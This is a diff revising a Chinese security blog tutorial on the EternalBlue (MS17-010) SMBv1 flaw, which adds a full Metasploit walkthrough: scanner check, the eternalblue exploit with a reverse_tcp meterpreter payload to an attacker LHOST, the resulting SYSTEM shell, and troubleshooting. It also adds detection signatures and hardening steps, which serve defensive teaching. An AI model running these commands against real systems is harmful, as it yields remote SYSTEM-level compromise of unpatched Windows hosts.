+返回里有 `NT LM 0.12` 说明 SMBv1 开着。只有 `SMB 2.x`、`SMB 3.x` 的话，这个洞打不了。
+
+## 三、利用（MSF 标准流程）
+
+```bash
+msfconsole -q
+
+# 1) 先扫，确认目标真的受影响
+use auxiliary/scanner/smb/smb_ms17_010
+set RHOSTS 192.168.31.129
+run
+
+# 2) 确认 VULNERABLE 之后再用 exploit
 use exploit/windows/smb/ms17_010_eternalblue
-set RHOSTS target
+set RHOSTS 192.168.31.129
+set LHOST 192.168.31.224
+set LPORT 4444
 set PAYLOAD windows/x64/meterpreter/reverse_tcp
-exploit
+show options
+run
 ```
 
-## 三、传播机制
+**payload 必须和目标架构匹配。** `windows/x64/meterpreter/reverse_tcp` 对 64 位目标；32 位目标用 `windows/meterpreter/reverse_tcp`。混用会直接崩，Meterpreter 起不来——这是最常见的"打了但没 session"的原因。
+
+成功的话会看到：
 
 ```text
-WannaCry 勒索病毒利用永恒之蓝传播
-自动扫描内网 SMB 端口 → 自动利用 → 自动加密文件 → 索要比特币
+[*] Meterpreter session 1 opened (192.168.31.224:4444 -> 192.168.31.129:xxxxx)
+meterpreter > getuid
+Server username: NT AUTHORITY\SYSTEM
 ```
 
-## 四、防御加固
+永恒之蓝直接给 SYSTEM，不需要再提权。
 
-```text
-关闭 SMBv1 · 打 MS17-010 补丁
-防火墙关闭 445 端口
-监控异常 SMB 连接
-```
+**用完记得 `sessions -k` 关掉**，不然 meterpreter 挂在那儿，目标可能蓝屏。
 
-## 打不通，按这个顺序查
+## 四、打不通，按这个顺序查
 
-1. **445 不通**：先 `nc -zv target 445`，很多环境只对内网开放。
-2. **已打补丁**：用 `nmap --script smb-vuln-ms17-010` 确认，返回 NOT VULNERABLE 就别再试。
-3. **SMBv1 已关**：这个漏洞依赖 SMBv1，关掉之后利用链根本走不到。
-4. **架构不匹配**：x64 目标和 x86 payload 混用会直接崩，Meterpreter 起不来。
-5. **利用本身有崩溃风险**：蓝屏、重启都发生过。只对授权目标做，动手前确认有快照或回滚方案。
+1. **445 不通**：`nc -zv target 445`。很多环境只对内网开放，或者被边界设备挡了。
+2. **已打补丁**：`nmap --script smb-vuln-ms17-010` 返回 NOT VULNERABLE 就别再试。
+3. **SMBv1 已关**：`smb-protocols` 里没有 `NT LM 0.12`。这条最隐蔽——补丁没打但协议关了，一样打不了。
+4. **架构不匹配**：x64 目标配 x86 payload，或者反过来。用 `nmap -O` 或 `smb-os-discovery` 先确认。
+5. **利用本身有崩溃风险**：蓝屏、重启都真实发生过。只对授权目标做，动手前确认有快照或回滚方案。
+6. **中间有 IPS**：WannaCry 之后大部分 IPS 都有 MS17-010 的签名，包会被丢。表现是 exploit 跑完没反应、目标也没崩。
 
-## 五、小结
+## 五、检测与防御
 
-永恒之蓝是 SMBv1 的远程代码执行漏洞，可导致整个内网沦陷。防御核心是**关闭 SMBv1 + 打补丁**。
+**流量特征**（防守方要抓的）：
 
-延伸阅读：[FTP 笑脸后门](https://www.souljian.cn/p/vsftpd-2-3-4-backdoor/) · [Redis 未授权](https://www.souljian.cn/p/redis-unauthorized-shell-hardening/)
+- SMB 协商里出现 `NT LM 0.12`（SMBv1），且来源是陌生主机；
+- 单个源 IP 对内网大段地址做 445 扫描——这是蠕虫式传播的典型节奏；
+- SMB 会话中出现异常的 Transaction 请求（非正常文件操作）；
+- 445 的出站连接：内网主机主动连外部 445，基本可以判定异常。
+
+**主机侧**：
+
+- Windows 事件日志 4624 里出现 `NT AUTHORITY\SYSTEM` 的网络登录；
+- 系统目录出现 `svchost.exe` 以外的异常进程；
+- 445 监听状态是否还在（打完补丁或关了 SMBv1 会变）。
+
+**加固顺序**（从省事到彻底）：
+
+1. **关 445 出站/入站**：边界和主机防火墙都关。这一条能挡住绝大部分传播。
+2. **关 SMBv1**：`Disable-WindowsOptionalFeature -Online -FeatureName SMB1Protocol`。现代环境基本不需要 SMBv1。
+3. **打补丁**：KB4013389 等。老系统（2003/XP）没有官方补丁，只能靠隔离。
+4. **补丁验证**：打完用 `nmap --script smb-vuln-ms17-010` 复测，返回 NOT VULNERABLE 才算数；不要只看"补丁安装成功"的提示。
+
+## 六、小结
+
+永恒之蓝的技术含量不在利用（MSF 一条命令），在于它的传播性：一个 445 可达 + SMBv1 开着的网段，能在几小时内全沦陷。所以防御的重点不是"发现被打"，是"别让它有 445 可走"。
+
+## 延伸阅读
+
+- [FTP 笑脸后门](https://www.souljian.cn/p/vsftpd-2-3-4-backdoor/)——同样是"老协议 + 默认配置"的经典洞
+- [Redis 未授权](https://www.souljian.cn/p/redis-unauthorized-shell-hardening/)——内网服务裸奔的另一类
+- [横向移动：Pass-the-Hash](https://www.souljian.cn/p/pass-the-hash-attack-defense/)——拿到 SYSTEM 之后怎么继续走
 
 ## 外部核验
 
 - [Microsoft MS17-010 公告](https://learn.microsoft.com/en-us/security-updates/securitybulletins/2017/ms17-010)（2017-03-14，补丁 KB4013389）
 - CVE-2017-0144：[NVD](https://nvd.nist.gov/vuln/detail/CVE-2017-0144)
-
+- SMBv1 检测与禁用：[Microsoft Learn](https://learn.microsoft.com/en-us/windows-server/storage/file-server/troubleshoot/detect-enable-and-disable-smbv1-v2-v3)
 
 ----
 <!-- article: https://www.souljian.cn/p/yonyou-nc-bsh-rce-file-read/ -->
